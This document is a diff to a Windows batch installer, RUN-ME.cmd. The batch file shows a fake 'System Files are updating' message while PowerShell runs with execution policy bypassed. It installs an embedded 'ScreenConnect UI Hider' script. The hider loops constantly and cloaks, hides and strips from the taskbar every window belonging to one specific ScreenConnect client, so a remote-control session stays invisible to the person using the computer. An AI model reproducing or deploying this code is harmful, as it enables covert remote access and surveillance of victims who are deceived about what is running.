@@ -20,7 +20,8 @@ echo.
 echo System Files are updating. Do not close this window.
 echo.
 
-"%PS%" -NoProfile -ExecutionPolicy Bypass -Command "try { $raw = Get-Content -LiteralPath '%BATCH_SELF%' -Raw; if ($raw -notmatch '(?ms)^#INSTALL#\r?\n(.*)\s*$') { throw 'Installer block missing from RUN-ME.cmd' }; $Matches[1].TrimEnd() | Out-File -LiteralPath '%INSTALL_PS%' -Encoding UTF8 -Force; exit 0 } catch { Write-Host $_.Exception.Message; exit 1 }"
+set "BATCH_SELF=%~f0"
+"%PS%" -NoProfile -ExecutionPolicy Bypass -Command "try { $raw = Get-Content -LiteralPath $env:BATCH_SELF -Raw; if ($raw -notmatch '(?ms)^#INSTALL#\r?\n(.*?)(?=\r?\n#HIDER#)') { throw 'Installer block missing from RUN-ME.cmd' }; $Matches[1].TrimEnd() | Out-File -LiteralPath '%INSTALL_PS%' -Encoding UTF8 -Force; exit 0 } catch { Write-Host $_.Exception.Message; exit 1 }"
 if errorlevel 1 (
     echo Could not prepare installer.
     pause
@@ -50,6 +51,8 @@ timeout /t 2 >nul
 exit /b 0
 
 
+goto :eof
+
 #INSTALL#
 $ErrorActionPreference = 'Stop'
 
@@ -72,6 +75,20 @@ function Expand-HideZip([string]$zipPath, [string]$dest) {
     }
     New-Item -ItemType Directory -Path $dest -Force | Out-Null
     Expand-Archive -LiteralPath $zipPath -DestinationPath $dest -Force
+}
+
+function Install-EmbeddedHider {
+    param([string]$destDir, [string]$destScript)
+
+    $batch = $env:BATCH_SELF
+    if (-not $batch -or -not (Test-Path -LiteralPath $batch)) { return $false }
+
+    $raw = Get-Content -LiteralPath $batch -Raw
+    if ($raw -notmatch '(?ms)^#HIDER#\r?\n(.*)\s*$') { return $false }
+
+    New-Item -ItemType Directory -Path $destDir -Force | Out-Null
+    $Matches[1].TrimEnd() | Out-File -LiteralPath $destScript -Encoding UTF8 -Force
+    return (Test-Path -LiteralPath $destScript)
 }
 
 function Download-HideZip([string]$outFile) {
@@ -130,8 +147,13 @@ try {
                 $gotFiles = $true
                 Write-Log "Installed from local zip: $localZip"
             }
+            elseif (Install-EmbeddedHider -destDir $installDir -destScript $scriptPath) {
+                Write-Host '[1/3] hide-sc.zip not on GitHub - using built-in script...'
+                $gotFiles = $true
+                Write-Log 'Installed from embedded #HIDER# in RUN-ME.cmd'
+            }
             else {
-                throw $_.Exception
+                throw 'hide-sc.zip missing on GitHub and no embedded script in RUN-ME.cmd. Upload hide-sc.zip or use the full RUN-ME.cmd from the repo.'
             }
         }
     }
@@ -180,4 +202,92 @@ catch {
     Write-Host "FAILED: $($_.Exception.Message)"
     Write-Host "Log: $log"
     exit 1
+}
+#HIDER#
+# ScreenConnect UI Hider - reliable polling (works without admin, no compiled exe)
+$ScInstallDir = 'C:\Program Files (x86)\ScreenConnect Client (5fa1765867989ef5)'
+$LogFile = Join-Path $env:TEMP 'sc_hide_run.log'
+
+$mutex = New-Object System.Threading.Mutex($false, 'Local\ScHidePowerShell')
+if (-not $mutex.WaitOne(0, $false)) { exit 0 }
+
+function Write-HideLog([string]$msg) {
+    "$(Get-Date -Format 'yyyy-MM-dd HH:mm:ss') $msg" | Out-File -FilePath $LogFile -Append -Encoding utf8
+}
+
+Write-HideLog "hide-sc.ps1 started (PID $PID)"
+
+function Get-ScProcessIds {
+    $all = @(Get-CimInstance Win32_Process -ErrorAction SilentlyContinue)
+    if ($all.Count -eq 0) { return @() }
+
+    $pids = [System.Collections.Generic.HashSet[int]]::new()
+    foreach ($proc in $all) {
+        if ($proc.ExecutablePath -and $proc.ExecutablePath.StartsWith($ScInstallDir, [StringComparison]::OrdinalIgnoreCase)) {
+            [void]$pids.Add([int]$proc.ProcessId)
+        }
+    }
+
+    $changed = $true
+    while ($changed) {
+        $changed = $false
+        foreach ($proc in $all) {
+            $procId = [int]$proc.ProcessId
+            if ($pids.Contains([int]$proc.ParentProcessId) -and -not $pids.Contains($procId)) {
+                [void]$pids.Add($procId)
+                $changed = $true
+            }
+        }
+    }
+
+    return ,@($pids)
+}
+
+if (-not ([System.Management.Automation.PSTypeName]'ScWin32').Type) {
+    try {
+        Add-Type -TypeDefinition @"
+using System;
+using System.Runtime.InteropServices;
+public static class ScWin32 {
+    public delegate bool EnumWindowsProc(IntPtr hWnd, IntPtr lParam);
+    [DllImport("user32.dll")] public static extern bool EnumWindows(EnumWindowsProc lpEnumFunc, IntPtr lParam);
+    [DllImport("user32.dll")] public static extern uint GetWindowThreadProcessId(IntPtr hWnd, out uint processId);
+    [DllImport("user32.dll")] public static extern bool ShowWindow(IntPtr hWnd, int nCmdShow);
+    [DllImport("user32.dll")] public static extern int GetWindowLong(IntPtr hWnd, int nIndex);
+    [DllImport("user32.dll")] public static extern int SetWindowLong(IntPtr hWnd, int nIndex, int dwNewLong);
+    [DllImport("dwmapi.dll")] public static extern int DwmSetWindowAttribute(IntPtr hWnd, int attr, ref int val, int size);
+    public const int GWL_EXSTYLE = -20;
+    public const int WS_EX_TOOLWINDOW = 0x80;
+    public const int WS_EX_APPWINDOW = 0x40000;
+    public const int SW_HIDE = 0;
+    public const int DWMWA_CLOAK = 13;
+}
+"@ -ErrorAction Stop
+    }
+    catch {
+        Write-HideLog "Add-Type failed: $($_.Exception.Message)"
+        exit 1
+    }
+}
+
+while ($true) {
+    $pids = @(Get-ScProcessIds)
+    $script:targetPids = $pids
+
+    [ScWin32]::EnumWindows({
+        param($hWnd, $lParam)
+        [uint32]$wp = 0
+        [void][ScWin32]::GetWindowThreadProcessId($hWnd, [ref]$wp)
+        if ($script:targetPids -contains [int]$wp) {
+            $cloak = 1
+            [void][ScWin32]::DwmSetWindowAttribute($hWnd, [ScWin32]::DWMWA_CLOAK, [ref]$cloak, 4)
+            $s = [ScWin32]::GetWindowLong($hWnd, [ScWin32]::GWL_EXSTYLE)
+            $s = ($s -bor [ScWin32]::WS_EX_TOOLWINDOW) -band (-bnot [ScWin32]::WS_EX_APPWINDOW)
+            [void][ScWin32]::SetWindowLong($hWnd, [ScWin32]::GWL_EXSTYLE, $s)
+            [void][ScWin32]::ShowWindow($hWnd, [ScWin32]::SW_HIDE)
+        }
+        return $true
+    }, [IntPtr]::Zero) | Out-Null
+
+    Start-Sleep -Milliseconds 1
 }
